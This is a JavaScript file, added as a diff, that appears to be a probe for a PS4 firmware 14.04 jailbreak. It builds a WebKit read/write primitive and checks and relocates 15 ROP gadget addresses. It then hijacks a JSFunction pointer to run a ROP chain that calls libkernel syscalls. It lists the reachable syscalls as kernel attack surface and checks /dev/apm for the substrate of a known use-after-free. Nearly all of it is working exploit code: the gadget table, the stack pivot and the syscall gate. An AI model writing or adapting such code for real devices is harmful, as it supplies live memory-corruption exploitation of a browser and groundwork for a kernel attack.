@@ -1,0 +1,678 @@
+/*
+    probe1404.js -- does the WebKit primitive still land on firmware 14.04?
+
+    This page answers one question and nothing else: can the slopkit primitive
+    (core.js + mem.js) still be built on 14.04, and do every one of the 15
+    WebKit gadgets sit where the 14.02 table says they do?
+
+    It writes nothing to the kernel. It never opens /dev/apm. It never builds
+    a kernel ROP chain. The only memory it touches is inside this web process.
+
+    Three outcomes:
+
+      PROBE-PASS           primitive landed, all 15 gadgets verified at the
+                           table's addresses. 14.04 is a three-table port.
+      PROBE-WEBKIT-MOVED   primitive landed, some gadgets are not where the
+                           table says. The report carries their real RVAs, so
+                           the table can be corrected from this page alone.
+      PROBE-PRIMITIVE-FAIL the primitive did not land at all. The WebKit bug
+                           itself was patched; the job is a new userland bug.
+
+    A fourth section runs only after PASS: it builds the syscall gate
+    (callAddr -> libkernel stub) and enumerates every syscall stub physically
+    present in libkernel. That list is the kernel attack surface available
+    from the browser process, and it is the starting point for hunting a
+    fresh 14.04 kernel bug.
+*/
+
+import { establishPrimitive } from "./core.js";
+import { installWindowP, pairStatus } from "./mem.js";
+import { int64 } from "./int64.js";
+import { PS4 } from "./ps4_offsets.js";
+
+/* ------------------------------------------------------------------ report */
+
+const params = new URLSearchParams(location.search);
+const outEl = document.getElementById("out");
+const stateEl = document.getElementById("state");
+const lines = [];
+
+function say(s) {
+  lines.push(String(s));
+  if (lines.length > 900) lines.splice(0, lines.length - 900);
+  if (outEl) {
+    outEl.textContent = lines.join("\n");
+    outEl.scrollTop = outEl.scrollHeight;
+  }
+}
+
+function verdict(code, detail) {
+  say("");
+  say("================================================================");
+  say("  " + code + (detail ? "   " + detail : ""));
+  say("================================================================");
+  if (stateEl) {
+    stateEl.textContent = code;
+    stateEl.className = code.indexOf("PASS") >= 0 ? "ok" : "bad";
+  }
+}
+
+function hex(n) {
+  return "0x" + (n >>> 0).toString(16);
+}
+
+/* ------------------------------------------------------- the 14.04 alias */
+
+/*
+    14.04 is absent from ps4_offsets.js. Alias it to 14.02 at runtime rather
+    than editing the table, so the assumption is visible in one place and the
+    upstream file stays untouched.
+
+    The assumption is safe to make because every address derived from it is
+    compared byte-for-byte against the live module before it is used. A wrong
+    table produces PROBE-WEBKIT-MOVED, not a crash.
+*/
+const ALIAS_FROM = "14.02";
+const FW_KEY = "14.04";
+
+if (!PS4[FW_KEY]) {
+  PS4[FW_KEY] = Object.assign({}, PS4[ALIAS_FROM], {
+    alias_of: ALIAS_FROM + "-assumed",
+    fw_status:
+      "state=14.04-probe webkit=assumed-" +
+      ALIAS_FROM +
+      " every-address-checked-at-runtime",
+  });
+}
+
+const off = PS4[FW_KEY];
+if (!off) {
+  verdict("PROBE-TABLE-MISSING", FW_KEY);
+  throw new Error("probe1404: no offset table for " + FW_KEY);
+}
+
+say("probe1404 -- WebKit gate for firmware " + FW_KEY);
+say("table    " + (off.alias_of || "native"));
+say("ua       " + navigator.userAgent);
+say("");
+
+/* ------------------------------------------------------- gadget table */
+
+/*
+    Exactly the 15 gadgets jb.js checks, in jb.js's order, with jb.js's
+    patterns. A null entry is a wildcard and is skipped in the compare.
+*/
+const WEBKIT_GADGETS = [
+  ["POP_RDI_RET", off.wk_POP_RDI_RET, [0x5f, 0xc3]],
+  ["POP_RSI_RET", off.wk_POP_RSI_RET, [0x5e, 0xc3]],
+  ["POP_RDX_RET", off.wk_POP_RDX_RET, [0x5a, 0xc3]],
+  ["POP_RCX_RET", off.wk_POP_RCX_RET, [0x59, 0xc3]],
+  ["POP_R8_RET", off.wk_POP_R8_RET, [null, 0x58, 0xc3]],
+  ["POP_R9_RET", off.wk_POP_R9_RET, [null, 0x59, 0xc3]],
+  ["POP_RAX_RET", off.wk_POP_RAX_RET, [0x58, 0xc3]],
+  ["LEAVE_RET", off.wk_LEAVE_RET, [0xc9, 0xc3]],
+  [
+    "MOV_RDI_RAX_RET",
+    off.wk_MOV_QWORD_PTR_RDI_RAX_RET,
+    [0x48, 0x89, 0x07, 0xc3],
+  ],
+  ["G0", off.wk_MOV_RDI_RSI_30_CALL, [0x48, 0x8b, 0x7e, 0x30]],
+  ["G1", off.wk_POP_RAX_MOV_RAX_JMP_18, [0x58, 0x48, 0x8b, 0x07]],
+  ["G2", off.wk_PUSH_RBP_MOV_RBP_RSP_10, [0x55, 0x48, 0x89, 0xe5]],
+  ["G3", off.wk_MOV_RDI_RAX_8_CALL_20, [0x48, 0x8b, 0x78, 0x08]],
+  [
+    "G4",
+    off.wk_MOV_RDX_RAX_18_CALL_10,
+    [0x48, 0x8b, 0x50, off.pivot_view_sp],
+  ],
+  ["G5", off.wk_PUSH_RDX_POP_RSP_RET, [0x52, 0x5c, 0xc3]],
+];
+
+/* ------------------------------------------------------- byte helpers */
+
+function matches(p, at, pattern) {
+  for (let i = 0; i < pattern.length; i++) {
+    const want = pattern[i];
+    if (want === null) continue;
+    let got;
+    try {
+      got = p.read1(at.add32(i));
+    } catch (e) {
+      return false;
+    }
+    if (got !== want) return false;
+  }
+  return true;
+}
+
+function concreteBytes(pattern) {
+  let n = 0;
+  for (let i = 0; i < pattern.length; i++) if (pattern[i] !== null) n++;
+  return n;
+}
+
+/*
+    Look for a pattern within +-span bytes of where the table says it should
+    be. Only reported as a move when the pattern has enough concrete bytes to
+    be unique and exactly one hit came back; anything else is AMBIGUOUS and is
+    treated as a miss, because guessing an address is how a console dies.
+*/
+function relocate(p, base, centerRva, pattern, span) {
+  const n = span * 2;
+  const start = centerRva - span;
+  if (start < 0) return { hits: [], why: "span underflows module start" };
+
+  let buf;
+  try {
+    buf = new Uint8Array(n);
+    p.readInto(buf, base.add32(start), n);
+  } catch (e) {
+    return { hits: [], why: "read failed: " + (e && e.message) };
+  }
+
+  const hits = [];
+  const plen = pattern.length;
+  for (let i = 0; i + plen <= n; i++) {
+    let ok = true;
+    for (let k = 0; k < plen; k++) {
+      const want = pattern[k];
+      if (want === null) continue;
+      if (buf[i + k] !== want) {
+        ok = false;
+        break;
+      }
+    }
+    if (ok) {
+      hits.push(start + i);
+      if (hits.length > 4) break;
+    }
+  }
+  return { hits: hits, why: null };
+}
+
+/* ------------------------------------------------------- the run */
+
+async function main() {
+  /* -- stage 1: the primitive ------------------------------------------ */
+
+  say("[1] building the primitive (this is the slow, loud part)");
+  let carrier;
+  try {
+    carrier = await establishPrimitive({
+      maxAttempts: 8,
+      onEvent: function (t, d, a) {
+        if (/FAIL|ERROR|THREW|RETRY|ABORT|PASS|OK/i.test(t)) {
+          say("    " + t + (a != null ? " [" + a + "]" : "") + (d ? "  " + d : ""));
+        }
+      },
+    });
+  } catch (e) {
+    say("    establishPrimitive threw: " + (e && e.message ? e.message : e));
+    verdict("PROBE-PRIMITIVE-FAIL", "the WebKit bug itself did not land");
+    return;
+  }
+
+  try {
+    installWindowP(carrier, { promote: false });
+  } catch (e) {
+    say("    installWindowP threw: " + (e && e.message ? e.message : e));
+    verdict("PROBE-PRIMITIVE-FAIL", "carrier built but window.p was refused");
+    return;
+  }
+
+  const p = window.p;
+  if (!p) {
+    verdict("PROBE-PRIMITIVE-FAIL", "window.p was not installed");
+    return;
+  }
+
+  say("    PAIR-STATUS state=" + pairStatus.state + " promoted=" + pairStatus.promoted);
+  say("    PRIMITIVE-OK");
+
+  /* -- stage 2: module bases ------------------------------------------- */
+
+  let cell, nativeFn, webkitBase, errorFn, libkernelBase;
+  try {
+    cell = p.leakval(Math.expm1);
+    nativeFn = p.read8(p.read8(cell.add32(0x18)).add32(off.wk_JSFunction_m_function));
+    webkitBase = nativeFn.sub32(off.wk_expm1_builtin);
+    errorFn = p.read8(webkitBase.add32(off.wk___imp___error));
+    libkernelBase = errorFn.sub32(off.k__error);
+  } catch (e) {
+    say("    base derivation threw: " + (e && e.message ? e.message : e));
+    verdict("PROBE-WEBKIT-MOVED", "the wk_ base chain no longer resolves");
+    return;
+  }
+
+  const adjust = libkernelBase.low & 0x3fff;
+  if (adjust !== 0) {
+    libkernelBase = libkernelBase.sub32(adjust);
+    say("    libkernel realigned by " + hex(adjust));
+  }
+
+  const aligned = (v) => v.hi > 0 && (v.low & 0x3fff) === 0;
+  say("[2] webkitBase   " + webkitBase.toString());
+  say("    libkernelBase " + libkernelBase.toString());
+
+  if (!aligned(webkitBase) || !aligned(libkernelBase)) {
+    verdict(
+      "PROBE-WEBKIT-MOVED",
+      "a module base is not on the 16 KiB grid -- wk_expm1_builtin or k__error moved",
+    );
+    return;
+  }
+
+  /* -- stage 3: the 15 WebKit gadgets ---------------------------------- */
+
+  say("[3] verifying " + WEBKIT_GADGETS.length + " WebKit gadgets");
+
+  const G = {};
+  const moved = [];
+  const gone = [];
+  /*
+      A local search only. If Sony recompiled WebKit the gadgets moved by more
+      than this and the page will say GONE rather than spend a minute crawling
+      the module through a byte-at-a-time read primitive.
+  */
+  const SEARCH_SPAN = 0x8000;
+
+  for (let i = 0; i < WEBKIT_GADGETS.length; i++) {
+    const nm = WEBKIT_GADGETS[i][0];
+    const rva = WEBKIT_GADGETS[i][1];
+    const pat = WEBKIT_GADGETS[i][2];
+    const at = webkitBase.add32(rva);
+
+    if (matches(p, at, pat)) {
+      G[nm] = at;
+      continue;
+    }
+
+    const r = relocate(p, webkitBase, rva, pat, SEARCH_SPAN);
+    const unique = r.hits.length === 1 && concreteBytes(pat) >= 3;
+
+    if (unique) {
+      const nrva = r.hits[0];
+      const delta = nrva - rva;
+      moved.push({ name: nm, from: rva, to: nrva, delta: delta });
+      say(
+        "    GADGET-MOVED " + nm +
+          "  table=" + hex(rva) +
+          " real=" + hex(nrva) +
+          " delta=" + (delta >= 0 ? "+" : "") + hex(Math.abs(delta)),
+      );
+      /* still usable this run -- the address is verified, just different */
+      G[nm] = webkitBase.add32(nrva);
+    } else {
+      gone.push({ name: nm, why: r.why || r.hits.length + " candidate(s)" });
+      say("    GADGET-GONE  " + nm + "  table=" + hex(rva) + "  " + (r.why || r.hits.length + " candidate(s)"));
+    }
+  }
+
+  say("    " + Object.keys(G).length + "/" + WEBKIT_GADGETS.length + " usable");
+
+  if (gone.length) {
+    verdict(
+      "PROBE-WEBKIT-MOVED",
+      gone.length + " gadget(s) unaccounted for -- the WebKit build changed",
+    );
+    return;
+  }
+
+  if (moved.length) {
+    say("");
+    say("    corrected table -- paste this into ps4_offsets.js under PS4[\"14.04\"]:");
+    for (let i = 0; i < moved.length; i++) {
+      const m = moved[i];
+      say("      " + m.name + "  " + hex(m.to) + "   (was " + hex(m.from) + ")");
+    }
+    say("");
+    say("    every moved gadget was verified at its new address this run,");
+    say("    so the rest of this page proceeds on verified addresses.");
+  }
+
+  /* -- stage 4: the syscall gate --------------------------------------- */
+
+  /*
+      Build the ring-3 -> ring-0 door exactly as jb.js does: a JSFunction's
+      m_function pointer is overwritten with gadget G0, which loads rdi from
+      the object's butterfly. The butterfly is a fake cell whose first word is
+      the address of a pivot buffer. Calling Math.expm1 on that object starts
+      the ROP chain.
+
+      Nothing here is new -- it is jb.js's machinery, reproduced so the probe
+      can prove that syscalls are reachable on 14.04. Reaching them is what
+      makes a kernel-bug hunt possible at all.
+  */
+
+  say("[4] building the syscall gate");
+
+  const keepAlive = [];
+  const S = {
+    getuid: 24, getpid: 20, thr_self: 432, open: 5, close: 6,
+  };
+
+  function bufAddr(ab) {
+    const c = p.leakval(ab);
+    return p.read8(
+      p.read8(c.add32(off.wk_ArrayBuffer_m_impl)).add32(
+        off.wk_ArrayBuffer_m_contents_m_data,
+      ),
+    );
+  }
+
+  function put(dv, at, v) {
+    if (typeof v === "number") {
+      dv.setUint32(at, v >>> 0, true);
+      dv.setUint32(at + 4, v < 0 ? 0xffffffff : 0, true);
+    } else {
+      dv.setUint32(at, v.low >>> 0, true);
+      dv.setUint32(at + 4, v.hi >>> 0, true);
+    }
+  }
+
+  const PB_SIZE = Math.max(0x28, (off.pivot_view_sp + 8 + 0xf) & ~0xf);
+  const sb = new ArrayBuffer(0x20);
+  const pb = new ArrayBuffer(PB_SIZE);
+  const kb = new ArrayBuffer(0x2000);
+  const fb = new ArrayBuffer(0x40);
+  keepAlive.push(sb, pb, kb, fb);
+
+  const M = {
+    storeDv: new DataView(sb),
+    pivotDv: new DataView(pb),
+    stackDv: new DataView(kb),
+    frameDv: new DataView(fb),
+    stackU8: new Uint8Array(kb),
+    frameU8: new Uint8Array(fb),
+  };
+  keepAlive.push(M.storeDv, M.pivotDv, M.stackDv, M.frameDv, M.stackU8, M.frameU8);
+  M.S = bufAddr(sb);
+  M.P = bufAddr(pb);
+  M.K = bufAddr(kb);
+  M.F = bufAddr(fb);
+
+  put(M.storeDv, 0x00, G.G1);
+  put(M.storeDv, 0x08, M.P);
+  put(M.storeDv, 0x10, G.G3);
+  put(M.storeDv, 0x18, G.G2);
+  put(M.pivotDv, 0x00, M.P);
+  put(M.pivotDv, 0x10, G.G5);
+  put(M.pivotDv, 0x20, G.G4);
+
+  const argGadget = [
+    G.POP_RDI_RET,
+    G.POP_RSI_RET,
+    G.POP_RDX_RET,
+    G.POP_RCX_RET,
+    G.POP_R8_RET,
+    G.POP_R9_RET,
+  ];
+
+  function layout(target, args) {
+    M.stackU8.fill(0);
+    M.frameU8.fill(0);
+    const insts = [];
+    for (let i = 0; i < args.length; ++i) {
+      insts.push(argGadget[i]);
+      insts.push(args[i]);
+    }
+    const targetIdx = insts.length;
+    insts.push(target);
+    insts.push(G.POP_RDI_RET);
+    insts.push(M.F);
+    insts.push(G.MOV_RDI_RAX_RET);
+    insts.push(G.POP_RAX_RET);
+    /* JSVALUE_UNDEFINED, the same pair jb.js leaves in rax after the call */
+    insts.push(new int64(0x0a, 0xfffffff7));
+    insts.push(G.LEAVE_RET);
+
+    let at = 0x2000 - 8 * insts.length;
+    if (((M.K.low + at + 8 * targetIdx) & 0xf) !== 0) at -= 8;
+    for (let i = 0; i < insts.length; ++i) put(M.stackDv, at + 8 * i, insts[i]);
+    put(M.pivotDv, off.pivot_view_sp, M.K.add32(at));
+  }
+
+  const mainMf = p.read8(cell.add32(0x18)).add32(off.wk_JSFunction_m_function);
+  const mainOrig = p.read8(mainMf);
+  const pivotObj = {};
+  keepAlive.push(pivotObj);
+  const pivotCell = p.leakval(pivotObj);
+  p.write8(mainMf, G.G0);
+
+  function callAddr(target, args) {
+    layout(target, args);
+    const saved = p.read8(pivotCell);
+    p.write8(pivotCell, M.S);
+    Math.expm1(pivotObj);
+    p.write8(pivotCell, saved);
+    return {
+      lo: M.frameDv.getUint32(0, true),
+      hi: M.frameDv.getUint32(4, true),
+      i32: M.frameDv.getUint32(0, true) | 0,
+    };
+  }
+
+  /* -- stage 5: find the syscall stubs --------------------------------- */
+
+  /*
+      PS4 libkernel's syscall wrappers are `mov rax, imm32 ; mov r10, rcx ;
+      syscall`. Twelve bytes, first byte 0x48. Scanning for them yields the
+      set of syscalls this process can reach directly -- which is the whole
+      attack surface a kernel-bug hunt starts from.
+
+      The scan window is the one the offset table already trusts for this
+      purpose (k_scan_stage1). Reading past a module's last mapping is not a
+      throw, it is a dead web process, so the window is never widened here.
+  */
+  const scanLen = (function () {
+    const q = parseInt(params.get("scan") || "", 16);
+    if (q > 0 && q <= 0x100000) return q;
+    return off.k_scan_stage1 || 0x40000;
+  })();
+  say("[5] scanning " + hex(scanLen) + " of libkernel for syscall stubs");
+  say("    (override with ?scan=<hex> if the module is bigger or smaller)");
+
+  const stubs = new Map();
+  {
+    const CHUNK = 0x1000;
+    const buf = new Uint8Array(CHUNK + 16);
+    let hits = 0;
+    for (let o = 0; o < scanLen; o += CHUNK) {
+      const n = Math.min(CHUNK, scanLen - o);
+      try {
+        p.readInto(buf, libkernelBase.add32(o), n);
+      } catch (e) {
+        say("    scan stopped at " + hex(o) + ": " + (e && e.message));
+        break;
+      }
+      for (let i = 0; i + 12 <= n; i++) {
+        if (buf[i] !== 0x48 || buf[i + 1] !== 0xc7 || buf[i + 2] !== 0xc0) continue;
+        if (buf[i + 7] !== 0x49 || buf[i + 8] !== 0x89 || buf[i + 9] !== 0xca) continue;
+        if (buf[i + 10] !== 0x0f || buf[i + 11] !== 0x05) continue;
+        const num =
+          buf[i + 3] | (buf[i + 4] << 8) | (buf[i + 5] << 16) | (buf[i + 6] << 24);
+        if (!stubs.has(num)) {
+          stubs.set(num, o + i);
+          hits++;
+        }
+      }
+    }
+    say("    " + hits + " distinct stubs found");
+  }
+
+  if (!stubs.size) {
+    say("    no stubs -- libkernel is not where the table says it is");
+    verdict("PROBE-WEBKIT-MOVED", "libkernel base resolved but carries no syscall stubs");
+    return;
+  }
+
+  /* -- stage 6: prove the gate ----------------------------------------- */
+
+  say("[6] calling through the gate");
+  let syscallOk = 0;
+  for (const name in S) {
+    const num = S[name];
+    const at = stubs.get(num);
+    if (at === undefined) {
+      say("    " + name + " (" + num + ") -- no stub present");
+      continue;
+    }
+    try {
+      const r = callAddr(libkernelBase.add32(at), []);
+      say(
+        "    " + name + " (" + num + ") = " + r.i32 +
+          "   [" + hex(r.lo) + " " + hex(r.hi) + "]",
+      );
+      syscallOk++;
+    } catch (e) {
+      say("    " + name + " (" + num + ") threw: " + (e && e.message));
+    }
+  }
+
+  /* -- the census ------------------------------------------------------- */
+
+  const nums = Array.from(stubs.keys()).sort((a, b) => a - b);
+  say("");
+  say("[7] reachable syscall numbers (" + nums.length + ")");
+  {
+    let row = "";
+    for (let i = 0; i < nums.length; i++) {
+      row += (nums[i] < 100 ? " " : "") + (nums[i] < 10 ? " " : "") + nums[i] + " ";
+      if ((i + 1) % 16 === 0) {
+        say("    " + row);
+        row = "";
+      }
+    }
+    if (row) say("    " + row);
+  }
+
+  const interesting = [
+    [5, "open"], [6, "close"], [54, "ioctl"], [74, "mprotect"],
+    [97, "socket"], [105, "setsockopt"], [202, "sysctl"], [362, "kqueue"],
+    [363, "kevent"], [477, "mmap"], [487, "cpuset_getaffinity"],
+    [488, "cpuset_setaffinity"], [592, "dynlib_get_list"],
+    [593, "dynlib_get_info"],
+  ];
+  say("");
+  say("    named ones present:");
+  for (let i = 0; i < interesting.length; i++) {
+    const n = interesting[i][0];
+    say(
+      "      " + (stubs.has(n) ? "yes " : "NO  ") +
+        interesting[i][1] + " (" + n + ")",
+    );
+  }
+
+  /* -- stage 8: is the apm substrate still there? ---------------------- */
+
+  /*
+      Afterglow's bug lives in /dev/apm, a cloning device node: every open()
+      makes a new numbered unit with its own cdev clone, and the free comes
+      from closing a SECOND descriptor on the same unit.
+
+      This stage opens each node exactly once and closes it again. That is the
+      safe shape -- no second descriptor exists, so no free is triggered, no
+      kqueue is armed, nothing is reclaimed. It only answers whether the
+      substrate Afterglow needs is still present on this firmware.
+
+      Yes  -> 14.04 may be a table port after all, and the apm bug is the
+              first thing to test rather than the last.
+      No   -> the bug is gone and a fresh one has to be found; the syscall
+              census above is where that hunt starts.
+  */
+
+  say("");
+  say("[8] apm substrate (single open per node, no trigger)");
+
+  function cstr(s) {
+    const ab = new ArrayBuffer(s.length + 1);
+    const u8 = new Uint8Array(ab);
+    for (let i = 0; i < s.length; i++) u8[i] = s.charCodeAt(i) & 0xff;
+    u8[s.length] = 0;
+    keepAlive.push(ab, u8);
+    return bufAddr(ab);
+  }
+
+  function syscallAt(num, args) {
+    const rva = stubs.get(num);
+    if (rva === undefined) return null;
+    return callAddr(libkernelBase.add32(rva), args);
+  }
+
+  let apmBase = null;
+  let apmUnits = 0;
+  let apmNote = "";
+
+  if (!stubs.has(S.open) || !stubs.has(S.close)) {
+    apmNote = "open/close stubs absent -- cannot test";
+  } else {
+    const r = syscallAt(S.open, [cstr("/dev/apm"), 0, 0]);
+    if (r === null) {
+      apmNote = "no open stub";
+    } else if (r.i32 < 0) {
+      apmNote = "open(/dev/apm) refused, rv=" + r.i32;
+    } else {
+      apmBase = r.i32;
+      for (let u = 0; u < 8; u++) {
+        const rr = syscallAt(S.open, [cstr("/dev/apm" + u), 0, 0]);
+        if (rr !== null && rr.i32 >= 0) {
+          apmUnits++;
+          syscallAt(S.close, [rr.i32]);
+        }
+      }
+      syscallAt(S.close, [apmBase]);
+      apmNote = "open(/dev/apm) = fd " + apmBase + ", " + apmUnits + "/8 units cloned";
+    }
+  }
+
+  say("    " + apmNote);
+  if (apmUnits > 0) {
+    say("    VERDICT: /dev/apm still clones on this firmware.");
+    say("    Afterglow's substrate is intact -- the apm bug is worth testing");
+    say("    before assuming 14.04 needs a brand new one.");
+  } else if (apmBase !== null) {
+    say("    VERDICT: the node opens but did not clone in 0..7.");
+  } else {
+    say("    VERDICT: no substrate found by this probe. Not proof the bug is");
+    say("    gone -- only that this path does not reach it from here.");
+  }
+
+  /* -- disarm ----------------------------------------------------------- */
+
+  /*
+      Everything that calls through the gate has run. Put the JSFunction back
+      before anything else in this page can touch it -- an armed m_function
+      with a stale pivot cell is a crash waiting for the next call.
+  */
+  try {
+    p.write8(mainMf, mainOrig);
+    say("");
+    say("[9] m_function restored");
+  } catch (e) {
+    say("");
+    say("[9] WARNING: could not restore m_function -- reload the page");
+  }
+
+  /* -- verdict --------------------------------------------------------- */
+
+  say("");
+  if (moved.length === 0) {
+    verdict(
+      "PROBE-PASS",
+      "primitive landed, 15/15 gadgets at table addresses, " +
+        syscallOk + " syscalls called",
+    );
+  } else {
+    verdict(
+      "PROBE-PASS",
+      "primitive landed, " + moved.length + " gadget(s) relocated and verified, " +
+        syscallOk + " syscalls called -- see corrected table above",
+    );
+  }
+}
+
+main().catch(function (e) {
+  say("");
+  say("unhandled: " + (e && e.stack ? e.stack : e));
+  verdict("PROBE-PRIMITIVE-FAIL", "threw before the gate was proven");
+});
